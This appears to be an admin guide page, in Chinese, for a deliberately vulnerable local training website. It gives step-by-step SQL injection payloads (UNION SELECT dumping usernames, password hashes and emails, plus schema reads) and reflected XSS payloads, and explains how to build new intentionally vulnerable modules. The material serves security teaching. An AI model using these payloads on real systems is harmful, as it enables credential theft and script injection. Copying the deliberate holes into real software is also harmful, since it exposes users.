@@ -1,0 +1,274 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>题解与配置｜泓远智联站点控制台</title>
+  <meta name="robots" content="noindex, nofollow">
+  <link rel="icon" type="image/svg+xml" href="/static/favicon.svg">
+  <link rel="stylesheet" href="/static/site.css">
+  <link rel="stylesheet" href="/static/admin.css">
+</head>
+<body class="admin-body">
+  <header class="admin-header">
+    <div class="admin-header-inner">
+      <a class="admin-brand" href="/admin">
+        <span class="admin-brand-mark">HY</span>
+        <span><strong>泓远智联</strong><small>站点控制台</small></span>
+      </a>
+      <div class="admin-header-actions">
+        <a href="/admin">返回控制台</a>
+        <a href="/" target="_blank" rel="noopener">查看网站 <span aria-hidden="true">↗</span></a>
+        <form class="admin-logout-form" method="post" action="/admin/logout">
+          <button class="admin-logout" type="submit">退出</button>
+        </form>
+      </div>
+    </div>
+  </header>
+
+  <main class="admin-main guide-main">
+    <div class="guide-head">
+      <p class="admin-kicker">PLAYBOOK</p>
+      <h1>题解与漏洞页面配置</h1>
+      <p>这里包含页面开关说明、SQL 注入与 XSS 的完整解题步骤，以及新增漏洞页面的方法。本页仅在 127.0.0.1 可访问。</p>
+      <div class="guide-head-meta">
+        <span>SQLi</span><span>XSS</span><span>模块化</span><span>本地环境</span>
+      </div>
+    </div>
+
+    <nav class="guide-toc" aria-label="题解目录">
+      <a href="#switches">01 页面与开关</a>
+      <a href="#sqli">02 SQL 注入题解</a>
+      <a href="#xss">03 XSS 题解</a>
+      <a href="#extend">04 新建漏洞页面</a>
+      <a href="#faq">05 常见问题</a>
+    </nav>
+
+    <section class="admin-panel guide-section" id="switches">
+      <div class="guide-section-head">
+        <span>01</span>
+        <div>
+          <h2>页面与开关</h2>
+          <p>控制台地址：<code>http://127.0.0.1:8080/admin</code></p>
+        </div>
+      </div>
+      <p>每个模块有两组独立开关，修改后立即生效，无需重启：</p>
+      <div class="guide-table-wrap">
+        <table class="guide-table">
+          <thead><tr><th>开关</th><th>开启</th><th>关闭</th></tr></thead>
+          <tbody>
+            <tr><td>页面访问</td><td>路由正常访问</td><td>路由返回 404，页面下线</td></tr>
+            <tr><td>漏洞模式</td><td>使用漏洞实现，可被利用</td><td>页面正常，使用参数化查询或输出转义</td></tr>
+          </tbody>
+        </table>
+      </div>
+      <div class="guide-callout">
+        <strong>当前默认状态</strong>
+        <span>新闻详情（SQLi）与站内搜索（XSS）均为页面在线、漏洞开启。</span>
+      </div>
+    </section>
+
+    <section class="admin-panel guide-section" id="sqli">
+      <div class="guide-section-head">
+        <span>02</span>
+        <div>
+          <h2>SQL 注入题解</h2>
+          <p>入口：新闻中心 → 新闻详情，路由 <code>/news/detail?id=1</code></p>
+        </div>
+      </div>
+
+      <h3>第 1 步：确认注入点</h3>
+      <p>正常访问时 <code>id=1</code> 返回第一篇新闻。把参数改为一个单引号：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>请求</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/news/detail?id=1'</code></pre>
+      </div>
+      <p>页面返回统一的 500 错误，服务端控制台出现 <code>sqlite3.OperationalError: unrecognized token</code>，说明参数进入了 SQL 语句。</p>
+
+      <h3>第 2 步：判断列数</h3>
+      <p>查询共返回 5 列。可以用 <code>ORDER BY</code> 验证：<code>ORDER BY 5</code> 正常，<code>ORDER BY 6</code> 报错。</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>请求</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/news/detail?id=1 ORDER BY 5
+/news/detail?id=1 ORDER BY 6</code></pre>
+      </div>
+
+      <h3>第 3 步：联合查询读取用户表</h3>
+      <p>让原查询返回空，再拼接 5 列数据。页面会把第 2、3、4 列分别渲染为标题、分类和日期：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Payload</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/news/detail?id=-1 UNION SELECT 1,username,password_hash,email,'&lt;p&gt;leak&lt;/p&gt;' FROM users</code></pre>
+      </div>
+      <p>成功后，页面标题会变成 <code>admin</code>，分类位置显示密码哈希，日期位置显示管理员邮箱。</p>
+
+      <h3>第 4 步：获取表结构</h3>
+      <p>通过 <code>sqlite_master</code> 查看数据库中还有哪些表：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Payload</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/news/detail?id=-1 UNION SELECT 1,name,sql,'2026-01-01','&lt;p&gt;schema&lt;/p&gt;' FROM sqlite_master WHERE type='table'</code></pre>
+      </div>
+
+      <h3>第 5 步：验证修复</h3>
+      <p>回到控制台，把「漏洞模式」关闭，再访问同样的 payload。页面仍然可以打开，但注入字符串会被当作普通参数处理，返回 404；正常访问 <code>?id=1</code> 不受影响。</p>
+      <div class="guide-callout is-warn">
+        <strong>提示</strong>
+        <span>浏览器会自动编码空格。如果直接复制到地址栏不生效，可以使用 URL 编码版本，例如 <code>%20</code> 表示空格、<code>%27</code> 表示单引号。</span>
+      </div>
+    </section>
+
+    <section class="admin-panel guide-section" id="xss">
+      <div class="guide-section-head">
+        <span>03</span>
+        <div>
+          <h2>反射型 XSS 题解</h2>
+          <p>入口：官网右上角搜索按钮，或直接访问 <code>/search</code></p>
+        </div>
+      </div>
+
+      <h3>第 1 步：找反射点</h3>
+      <p>搜索一个普通关键词，例如「智能工厂」。页面标题和结果统计中都会出现这个关键词：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>请求</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/search?q=智能工厂</code></pre>
+      </div>
+
+      <h3>第 2 步：注入测试 payload</h3>
+      <p>把关键词替换成带事件处理器的图片标签：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Payload</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/search?q=&lt;img src=x onerror=alert(document.domain)&gt;</code></pre>
+      </div>
+      <p>页面加载后弹出一个显示 <code>127.0.0.1</code> 的对话框，说明脚本在站点源下执行。</p>
+
+      <h3>第 3 步：URL 编码版本</h3>
+      <p>如果使用的浏览器或终端改写了特殊字符，可以直接打开下面这个编码后的链接：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Payload</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>/search?q=%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E</code></pre>
+      </div>
+      <p>也可以使用 <code>&lt;script&gt;alert('xss')&lt;/script&gt;</code>。关键词被原样插入结果页的 <code>&lt;h1&gt;</code> 和结果统计中，因此两类标签都能执行。</p>
+
+      <h3>第 4 步：验证修复</h3>
+      <p>在控制台关闭「漏洞模式」后重新访问同一个 payload。页面仍正常显示搜索结果，但标签会被转义成文本，弹窗不再执行。</p>
+    </section>
+
+    <section class="admin-panel guide-section" id="extend">
+      <div class="guide-section-head">
+        <span>04</span>
+        <div>
+          <h2>新建一个漏洞页面</h2>
+          <p>复制模板即可，不需要修改主路由。</p>
+        </div>
+      </div>
+
+      <ol class="guide-steps">
+        <li><strong>复制模板目录</strong><br>把 <code>modules/_template</code> 复制为 <code>modules/your_page</code>，目录名不要以下划线开头。</li>
+        <li><strong>修改 module.json</strong><br>设置唯一的 <code>id</code>、页面名称、路由和漏洞类型。示例见下方。</li>
+        <li><strong>编写 handler.py</strong><br>实现 <code>handle(query, enabled)</code>，根据 <code>enabled</code> 选择漏洞实现或安全实现。</li>
+        <li><strong>编写 page.html</strong><br>用 <code>sitecore.render_page()</code> 套用全站统一的页头页脚。</li>
+        <li><strong>重新扫描</strong><br>回到 <code>/admin</code>，点击「重新扫描模块」，新页面和两组开关会立即出现。</li>
+      </ol>
+
+      <h3>module.json 示例</h3>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>JSON</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>{
+  "id": "careers",
+  "name": "招聘职位",
+  "route": "/careers/job",
+  "vuln_type": "SQL 注入",
+  "vuln_short": "SQLi",
+  "description": "职位编号直接拼接进 SQL 查询，关闭后使用参数化查询。",
+  "default_page_enabled": true,
+  "default_enabled": true
+}</code></pre>
+      </div>
+
+      <h3>handler.py 约定</h3>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>Python</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>def handle(query, enabled):
+    # query: parse_qs 解析后的参数，值为列表
+    # enabled: 当前模块的漏洞模式是否开启
+    # 返回: (完整 HTML, HTTP 状态码)
+    return html, 200</code></pre>
+      </div>
+
+      <div class="guide-callout">
+        <strong>注意</strong>
+        <span>控制台里的「漏洞类型」只是展示标签；真正的漏洞逻辑写在对应模块的 <code>handler.py</code> 中。新建独立页面后，还需要在产品页面或导航中加入入口链接，用户才能从官网点击进入。</span>
+      </div>
+    </section>
+
+    <section class="admin-panel guide-section" id="faq">
+      <div class="guide-section-head">
+        <span>05</span>
+        <div>
+          <h2>常见问题</h2>
+          <p>启动、端口和状态重置。</p>
+        </div>
+      </div>
+
+      <h3>页面打不开或 404</h3>
+      <ul class="guide-list">
+        <li>确认控制台中对应模块的「页面访问」为开启状态。</li>
+        <li>如果页面访问开启、漏洞关闭，页面仍然可以访问，只是漏洞失效。</li>
+        <li>确认服务已启动，访问 <code>http://127.0.0.1:8080</code>。</li>
+      </ul>
+
+      <h3>端口被占用</h3>
+      <p>关闭占用 8080 的程序，或使用其他端口启动：</p>
+      <div class="guide-code">
+        <div class="guide-code-head"><span>PowerShell</span><button class="guide-copy" type="button">复制</button></div>
+        <pre><code>$env:PORT = "8081"
+python app.py --open</code></pre>
+      </div>
+
+      <h3>恢复初始状态</h3>
+      <p>停止服务后，删除 <code>data/site.db</code> 与 <code>data/modules.json</code>，再次启动即可重新生成初始数据，所有模块恢复为默认上线、漏洞开启。</p>
+
+      <div class="guide-back"><a class="btn btn-dark" href="/admin">返回控制台 <span aria-hidden="true">→</span></a></div>
+    </section>
+  </main>
+
+  <footer class="admin-footer">
+    <span>泓远智联 · 站点控制台</span>
+    <span>Horizon Site Operations / Playbook</span>
+  </footer>
+
+  <script>
+    document.querySelectorAll(".guide-copy").forEach(function (button) {
+      button.addEventListener("click", function () {
+        var code = button.closest(".guide-code").querySelector("code");
+        var text = code ? code.innerText : "";
+        function done() {
+          var old = button.textContent;
+          button.textContent = "已复制";
+          window.setTimeout(function () { button.textContent = old; }, 1500);
+        }
+        if (navigator.clipboard && window.isSecureContext) {
+          navigator.clipboard.writeText(text).then(done).catch(fallback);
+        } else {
+          fallback();
+        }
+        function fallback() {
+          var area = document.createElement("textarea");
+          area.value = text;
+          area.style.position = "fixed";
+          area.style.opacity = "0";
+          document.body.appendChild(area);
+          area.select();
+          try {
+            document.execCommand("copy");
+            done();
+          } catch (err) {
+            button.textContent = "复制失败";
+            window.setTimeout(function () { button.textContent = "复制"; }, 1500);
+          }
+          document.body.removeChild(area);
+        }
+      });
+    });
+  </script>
+</body>
+</html>
